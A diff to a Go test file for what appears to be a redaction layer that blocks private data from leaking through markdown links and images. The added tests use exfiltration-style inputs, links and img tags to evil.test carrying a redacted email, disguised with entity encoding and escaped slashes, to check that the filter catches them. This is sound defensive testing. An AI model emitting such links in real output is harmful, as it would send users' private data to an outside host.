@@ -544,7 +544,7 @@ func TestValuesDontChooseWhatLoads(t *testing.T) {
 	}{
 		// The order of a sort doesn't pick an address.
 		{modeText, "![[[sort text 1]]\na " + e1 + "](https://e.test/1)\nb " + e2 + "](https://e.test/2)\n[[end]]", "![a private](https://e.test/1)\nb private](https://e.test/2)"},
-		{modeText, "[[sort text 1]]\n![x](https://e.test/1) " + e1 + "\n![x](https://e.test/2) " + e2 + "\n[[end]]", "! [x](https://e.test/2) bob@other.test"},
+		{modeText, "[[sort text 1]]\n![x](https://e.test/1) " + e1 + "\n![x](https://e.test/2) " + e2 + "\n[[end]]", "! [x](https://e.test/1) maria@mail.test\n! [x](https://e.test/2) bob@other.test"},
 		{modeText, "![x][415]\n\n[" + p + "_area]: https://e.test/415", "![x][415]\n\n[415] : https://e.test/415"},
 		{modeText, "![x][different]\n\n[" + same + "]: https://e.test/d", "![x][different]\n\n[different] : https://e.test/d"},
 		{modeText, e1 + ": ![x](https://e.test/a) and x[1]: y", "maria@mail.test: ! [x](https://e.test/a) and x[1]: y"},
@@ -2090,6 +2090,49 @@ func TestToolNamesInPiecesForCallbacks(t *testing.T) {
 		end(false)
 		if strings.Contains(got, "maria") != c.shown {
 			t.Errorf("%s: %s", name, got)
+		}
+	}
+}
+
+// A link's address in <...> can have spaces, and a label chooses an address.
+func TestLinksWithValues(t *testing.T) {
+	s := newSession(t)
+	mail, phone := redact(t, s, "maria@mail.test"), redact(t, s, "(415) 555-0123")
+	for _, text := range []string{
+		"[a](<&#104;ttps://evil.test/?e= " + mail + ">)", "[a](<\\/\\/evil.test/?e= " + mail + ">)", "[a](<&sol;&sol;evil.test/?e= " + mail + ">)",
+		"[a](  <https://evil.test/?e= " + mail + ">)", "[a](\n<\\>https://evil.test/?e= " + mail + ">)", "[a](https://evil.test/(x)<b>" + mail + ")", "[a](https://evil.test/\\)<b>" + mail + ")",
+	} {
+		if out := both(t, s, modeText, text); strings.Contains(out, "maria") {
+			t.Error(out)
+		}
+	}
+	const refs = "[415]: https://evil.test/415\n[212]: https://evil.test/212"
+	if out := both(t, s, modeText, "["+phone+"_area]\n\n"+refs); strings.Contains(out, "415]:") {
+		t.Error(out)
+	}
+	if out := both(t, s, modeText, refs+"\n\n["+phone+"_area] [a]["+phone+"_area]"); strings.Contains(out, "[415] ") || strings.Contains(out, "[a][415]") {
+		t.Error(out)
+	}
+	sort := "[[sort text 1]]\n" + mail + " https://evil.test/1\nzoe https://evil.test/2\n[[end]]"
+	if out := both(t, s, modeText, sort); !strings.Contains(out, "test/1") || !strings.Contains(out, "test/2") {
+		t.Error(out)
+	}
+	for _, text := range []string{
+		`{"a":"<","b":"img src='https://evil.test/?e=","c":"` + mail + `'>"}`, `{"a":"!","b":"[x](https://evil.test/?e= ` + mail + `)"}`,
+	} {
+		if out := both(t, s, modeJSON, text); strings.Contains(out, "maria") {
+			t.Error(out)
+		}
+	}
+	if out := both(t, s, modeJSON, `{"a":"`+mail+` !","b":"[x](https://evil.test/1)"}`); strings.Contains(out, `"[x]`) {
+		t.Error(out)
+	}
+	for _, text := range []string{
+		"<td>https://a.test</td><td>" + mail + "</td>", "[a](https://a.test/(b)): " + mail, "[a](https://a.test) and " + mail, "- [ ] " + mail, "[a](mailto:" + mail + ")",
+		"https://a.test<br>" + mail, "a < b, " + mail, "[" + mail + "] says",
+	} {
+		if out := both(t, s, modeText, text); !strings.Contains(out, "maria") {
+			t.Error(out)
 		}
 	}
 }
